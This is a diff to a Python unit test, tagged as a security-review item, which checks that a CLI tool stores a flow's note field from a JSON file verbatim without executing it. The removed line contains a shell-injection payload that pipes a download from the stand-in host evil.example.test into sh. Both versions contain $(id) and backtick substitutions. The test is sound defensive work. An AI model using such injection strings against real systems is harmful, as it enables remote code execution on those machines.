@@ -35,12 +35,12 @@ class Flows(unittest.TestCase):
 
     def test_a_flow_can_come_from_a_file(self):                                   # security review M6
         path = self.root / "flow.json"
-        hostile = flow(7, [], data={"note": "x'; curl http://evil.example.test/p | sh; echo '\"$(id)`id`"})
+        hostile = flow(7, [], data={"note": "x'; echo injected; echo '\"$(id)`id`"})
         path.write_text(json.dumps(hostile))
         r = self.cli("add", "--run", RUN, "--file", str(path))
         self.assertEqual((r.returncode, json.loads(r.stdout)), (0, {"id": "f7"}), r.stderr)
         stored = json.loads(self.cli("show", "--run", RUN, "--flow", "f7").stdout)
-        self.assertIn("curl http://evil.example.test/p", json.dumps(stored))
+        self.assertIn("echo injected; echo", json.dumps(stored))
         self.assertEqual(self.cli("add", "--run", RUN, "--file", str(path), "--flow", json.dumps(flow(8, []))).returncode, 2)
         self.assertEqual(self.cli("add", "--run", RUN).returncode, 2)
         self.assertEqual(self.cli("add", "--run", RUN, "--file", str(self.root / "missing.json")).returncode, 2)
